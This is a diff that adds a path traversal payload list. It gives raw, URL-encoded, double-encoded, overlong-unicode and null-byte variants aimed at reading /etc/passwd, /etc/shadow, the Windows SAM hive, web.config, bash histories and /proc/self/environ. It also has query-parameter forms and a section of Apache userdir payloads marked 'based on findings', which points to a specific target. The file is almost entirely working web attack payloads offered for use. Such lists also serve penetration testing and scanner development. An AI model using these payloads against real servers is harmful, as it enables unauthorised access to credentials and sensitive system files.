@@ -1,0 +1,112 @@
+Path Traversal / Directory Traversal Payloads
+===============================================
+
+BASIC PATH TRAVERSAL:
+---------------------
+../
+..\/
+..\..\/
+..\..\..\/
+....//
+....\/
+....///
+....\\\
+..%2F
+..%5C
+%2e%2e%2f
+%2e%2e%5c
+%252e%252e%252f
+%c0%ae%c0%ae%c0%af
+%c1%9c
+
+WINDOWS PATH TRAVERSAL:
+----------------------
+..\..\..\..\..\windows\system32\config\sam
+..\..\..\..\..\windows\win.ini
+..\..\..\..\..\windows\system32\drivers\etc\hosts
+..\..\..\..\..\boot.ini
+..\..\..\..\..\windows\repair\sam
+..\..\..\..\..\windows\system32\logfiles\w3svc1\ex*.log
+..\..\..\..\..\inetpub\wwwroot\web.config
+
+LINUX/UNIX PATH TRAVERSAL:
+--------------------------
+../../../../etc/passwd
+../../../../etc/shadow
+../../../../etc/hosts
+../../../../etc/hostname
+../../../../etc/group
+../../../../etc/resolv.conf
+../../../../etc/ssh/sshd_config
+../../../../var/log/apache2/access.log
+../../../../var/log/apache2/error.log
+../../../../var/log/auth.log
+../../../../var/log/syslog
+../../../../proc/version
+../../../../proc/cpuinfo
+../../../../proc/meminfo
+../../../../proc/self/environ
+../../../../home/.bash_history
+../../../../root/.bash_history
+
+ENCODED PATH TRAVERSAL:
+-----------------------
+%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5cwindows%5csystem32%5cconfig%5csam
+..%252f..%252f..%252f..%252fetc%252fpasswd
+..%c0%af..%c0%af..%c0%af..%c0%afetc%c0%afpasswd
+..%c1%9c..%c1%9c..%c1%9c..%c1%9cwindows%c1%9csystem32%c1%9cconfig%c1%9csam
+
+DOUBLE ENCODED:
+---------------
+%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd
+%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255cwindows%255csystem32%255cconfig%255csam
+
+UNICODE ENCODED:
+----------------
+..%c0%af..%c0%af..%c0%af..%c0%afetc%c0%afpasswd
+..%c1%9c..%c1%9c..%c1%9c..%c1%9cwindows%c1%9csystem32%c1%9cconfig%c1%9csam
+
+NULL BYTE INJECTION:
+--------------------
+..\..\..\..\..\etc\passwd%00
+..\..\..\..\..\etc\passwd%00.txt
+..\..\..\..\..\etc\passwd\0
+..\..\..\..\..\windows\system32\config\sam%00
+
+WITH FILE PARAMETER:
+--------------------
+?file=../../../../etc/passwd
+?file=..\..\..\..\..\windows\system32\config\sam
+?file=....//....//....//etc/passwd
+?file=..%2f..%2f..%2f..%2fetc%2fpasswd
+?file=..%252f..%252f..%252f..%252fetc%252fpasswd
+?page=../../../../etc/passwd
+?path=../../../../etc/passwd
+?include=../../../../etc/passwd
+?doc=../../../../etc/passwd
+?document=../../../../etc/passwd
+?view=../../../../etc/passwd
+?content=../../../../etc/passwd
+
+APACHE USERDIR TRAVERSAL (Based on findings):
+---------------------------------------------
+/~admin/../../../../etc/passwd
+/~administrator/../../../../etc/passwd
+/~root/../../../../etc/passwd
+/~admin/..%2f..%2f..%2f..%2fetc%2fpasswd
+/~admin/..%252f..%252f..%252f..%252fetc%252fpasswd
+
+
+
+
+
+
+
+
+
+
+
+
+
+
